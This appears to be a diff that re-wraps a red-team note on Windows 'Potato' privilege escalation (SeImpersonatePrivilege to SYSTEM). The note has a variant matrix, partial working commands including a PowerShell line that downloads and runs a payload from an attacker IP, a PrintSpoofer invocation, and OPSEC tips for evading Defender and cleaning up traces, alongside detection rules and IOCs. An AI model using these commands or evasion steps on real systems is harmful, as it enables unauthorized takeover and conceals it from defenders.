@@ -1,25 +1,36 @@
 # Token Impersonation — The Potato Family (SeImpersonatePrivilege → SYSTEM)
 
-ATT&CK: T1134.001 (Token Impersonation/Theft), T1134.002 (Create Process with Token),
+ATT&CK: T1134.001 (Token Impersonation/Theft), T1134.002 (Create Process with
+Token),
 T1134.003 (Make and Impersonate Token). CWE-269 (Improper Privilege Management),
 CWE-250 (Execution with Unnecessary Privileges).
 
 ## Theory / Mechanism
 
-Windows tokens come in two flavours: **primary** (a process's identity) and **impersonation**
-(a thread temporarily acting as another identity). Impersonation has four levels —
-Anonymous < Identification < **Impersonation** < **Delegation**. You need Impersonation or
+Windows tokens come in two flavours: **primary** (a process's identity) and
+**impersonation**
+(a thread temporarily acting as another identity). Impersonation has four levels
+—
+Anonymous < Identification < **Impersonation** < **Delegation**. You need
+Impersonation or
 Delegation level to actually *use* a captured token to launch a process.
 
-`SeImpersonatePrivilege` (held by default by service accounts: IIS `APPPOOL`, MSSQL `sqlservr`,
-many scheduled-task service accounts, Local/Network Service) lets a thread impersonate any token
-it can obtain. The entire **Potato** family weaponizes this: trick a *privileged* Windows service
-(running as SYSTEM) into authenticating to a listener you control, capture the resulting SYSTEM
-token via local NTLM/DCOM, then `CreateProcessWithTokenW` / `CreateProcessAsUserW` to spawn a
+`SeImpersonatePrivilege` (held by default by service accounts: IIS `APPPOOL`,
+MSSQL `sqlservr`,
+many scheduled-task service accounts, Local/Network Service) lets a thread
+impersonate any token
+it can obtain. The entire **Potato** family weaponizes this: trick a
+*privileged* Windows service
+(running as SYSTEM) into authenticating to a listener you control, capture the
+resulting SYSTEM
+token via local NTLM/DCOM, then `CreateProcessWithTokenW` /
+`CreateProcessAsUserW` to spawn a
 SYSTEM process. High integrity is **not** required — only the privilege.
 
-Different Potatoes coerce SYSTEM through different RPC/COM surfaces; which one fires depends on OS
-build, installed .NET runtime, patch level, and what RPC/COM endpoints are still reachable.
+Different Potatoes coerce SYSTEM through different RPC/COM surfaces; which one
+fires depends on OS
+build, installed .NET runtime, patch level, and what RPC/COM endpoints are still
+reachable.
 
 ## Modern 2024-2026 variant matrix (verified)
 
@@ -34,13 +45,17 @@ build, installed .NET runtime, patch level, and what RPC/COM endpoints are still
 | **PrintSpoofer** | Spooler named pipe (MS-RPRN) | Win10/Server 2016–2019 | Classic; broken where Spooler disabled |
 | **JuicyPotatoNG** | DCOM CLSID, local | ≤ Server 2016 mostly | Legacy; try when newer ones fail |
 
-- **DeadPotato** = GodPotato chain + baked-in post-ex helpers (noisier; higher AV flags).
-- **Server 2025**: no dedicated public variant confirmed yet, but the DCOM/COM architecture is shared
+- **DeadPotato** = GodPotato chain + baked-in post-ex helpers (noisier; higher
+  AV flags).
+- **Server 2025**: no dedicated public variant confirmed yet, but the DCOM/COM
+  architecture is shared
   with 2022 — GodPotato/SigmaPotato/PrintNotifyPotato typically still fire; verify on a live target.
-- **Stripped token?** Local/Network Service shells often show a *filtered* token without
+- **Stripped token?** Local/Network Service shells often show a *filtered* token
+  without
   `SeImpersonatePrivilege`. Recover the account's default privilege set with **FullPowers**, then
   run the Potato.
-- Real-world: operators (e.g. Ink Dragon) fire **PrintNotifyPotato** right after ViewState/SharePoint
+- Real-world: operators (e.g. Ink Dragon) fire **PrintNotifyPotato** right after
+  ViewState/SharePoint
   RCE to pivot `w3wp.exe` → SYSTEM before deploying implants.
 
 ## Complete working commands
@@ -76,7 +91,8 @@ powershell -c "$b=(New-Object Net.WebClient).DownloadData('http://10.10.14.5/Sig
 .\PrintSpoofer64.exe -i -c "cmd"
 ```
 
-`scripts/check_potato.py` parses `whoami /priv` + an OS/build string and recommends which Potato to
+`scripts/check_potato.py` parses `whoami /priv` + an OS/build string and
+recommends which Potato to
 try first (and whether FullPowers is needed), encoding the matrix above.
 
 ## Named-pipe / token primitives (build-your-own)
@@ -123,23 +139,33 @@ detection:
 level: medium
 ```
 
-IOCs: SYSTEM-integrity `cmd/powershell` whose parent is a service worker (`w3wp`,`sqlservr`);
-4674 "operation on privileged object" bursts; named pipe `\\.\pipe\` create followed immediately by
-`ImpersonateNamedPipeClient`; 4624/4648 local NTLM logon to self; DCOM/OXID RPC to 127.0.0.1.
+IOCs: SYSTEM-integrity `cmd/powershell` whose parent is a service worker
+(`w3wp`,`sqlservr`);
+4674 "operation on privileged object" bursts; named pipe `\\.\pipe\` create
+followed immediately by
+`ImpersonateNamedPipeClient`; 4624/4648 local NTLM logon to self; DCOM/OXID RPC
+to 127.0.0.1.
 
 ## OPSEC
 
-- The SYSTEM-child-of-service-worker process tree is the single biggest tell. Spawn your implant
+- The SYSTEM-child-of-service-worker process tree is the single biggest tell.
+  Spawn your implant
   with a benign-looking parent or migrate immediately; avoid `cmd.exe /c whoami` as the elevated cmd.
-- Prefer `SigmaPotato` reflection (no binary on disk) or `PrintNotifyPotato` (no RPC redirector that
+- Prefer `SigmaPotato` reflection (no binary on disk) or `PrintNotifyPotato` (no
+  RPC redirector that
   Defender's network signatures catch). `RoguePotato` needs outbound 135 → blocked/loud on many nets.
-- Try-and-iterate: a failed Potato is comparatively quiet, but each attempt spawns the tell-tale tree.
+- Try-and-iterate: a failed Potato is comparatively quiet, but each attempt
+  spawns the tell-tale tree.
   Use `check_potato.py` to minimize wrong attempts.
-- Clean up: remove any dropped `*Potato*.exe`, kill orphaned pipe servers, delete added local users.
+- Clean up: remove any dropped `*Potato*.exe`, kill orphaned pipe servers,
+  delete added local users.
 
 ## References
 
-- BeichenDream/GodPotato; tylerdotrar/SigmaPotato; itm4n/PrintSpoofer & FullPowers
-- antonioCoco/JuicyPotatoNG & RoguePotato; zcgonvh/EfsPotato; bugch3ck/PrintNotifyPotato; DCOMPotato
-- HackTricks — "RoguePotato, PrintSpoofer, SharpEfsPotato, GodPotato" and "Abusing Tokens" (2025)
+- BeichenDream/GodPotato; tylerdotrar/SigmaPotato; itm4n/PrintSpoofer &
+  FullPowers
+- antonioCoco/JuicyPotatoNG & RoguePotato; zcgonvh/EfsPotato;
+  bugch3ck/PrintNotifyPotato; DCOMPotato
+- HackTricks — "RoguePotato, PrintSpoofer, SharpEfsPotato, GodPotato" and
+  "Abusing Tokens" (2025)
 - bytejmp.com — "The Potato Family — Windows Privilege Escalation (2016–2024)"
